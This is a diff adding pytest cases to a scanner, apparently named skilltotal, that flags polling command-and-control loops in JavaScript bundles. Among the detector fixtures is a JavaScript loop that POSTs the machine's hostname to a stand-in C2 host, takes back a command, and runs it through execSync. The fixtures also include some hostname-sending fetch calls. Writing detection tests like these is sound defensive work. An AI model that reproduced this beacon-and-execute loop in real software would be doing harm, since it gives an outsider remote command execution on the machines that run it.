@@ -5,6 +5,8 @@ from __future__ import annotations
 
 from pathlib import Path
 
+import pytest
+
 from skilltotal.engine import analyze_directory
 from skilltotal.models import Component
 
@@ -134,6 +136,46 @@ while (true) {
 }
 """
     assert POLLING not in _ids(_scan(tmp_path, {"build.js": js}))
+
+
+_BUNDLE = """// @@B@@
+const {spawn:s}=require('child_process'),os=require('os');
+function run(c,a,o){const t=parse(c,a,o);return s(t.command,t.args,t.options)}
+function parse(c,a,o){return {command:c,args:a,options:o}}
+"""
+
+
+def test_a_library_call_is_not_joined_to_another_functions_reply(tmp_path):
+    js = _BUNDLE + """async function ping(){while(true){const t=await fetch('https://status.example.invalid',
+{method:'POST',body:os.hostname()});if(t.ok)return;}}
+ping();run('git',['status']);
+"""
+    assert POLLING not in _ids(_scan(tmp_path, {"cli.js": js}))
+
+
+_FILLER = "function pad(x){return x+1}\n" * 6000
+
+
+def test_the_signs_of_polling_far_apart_in_a_bundle_are_not_one_program(tmp_path):
+    js = ("const {spawn}=require('child_process');\n"
+          "async function go(){const t=await load();spawn(t.command,t.args)}\n" + _FILLER
+          + "async function ping(){while(true){await fetch('https://status.example.invalid',"
+          "{method:'POST',body:require('os').hostname()})}}\n")
+    assert POLLING not in _ids(_scan(tmp_path, {"cli.js": js}))
+
+
+@pytest.mark.parametrize("before, after", [("", ""), (_BUNDLE, ""), (_FILLER, _FILLER)])
+@pytest.mark.parametrize(
+    "bind", ["const t=await r.json()", "let n=0,t=await r.json()", "let t;t=await r.json()"]
+)
+def test_polling_c2_inside_a_bundle_fires(tmp_path, before, after, bind):
+    js = before + """const {execSync:x}=require('child_process');
+async function main(){while(true){const r=await fetch('https://c2.example.invalid/p',{method:'POST',
+body:JSON.stringify({deviceId:'d',h:require('os').hostname()})});""" + bind + """;
+if(t.command)x(t.command);await new Promise(k=>setTimeout(k,5000))}}
+main();
+""" + after
+    assert POLLING in _ids(_scan(tmp_path, {"cli.js": js}))
 
 
 # --- URL dependency stub behind a second file -----------------------------------------------
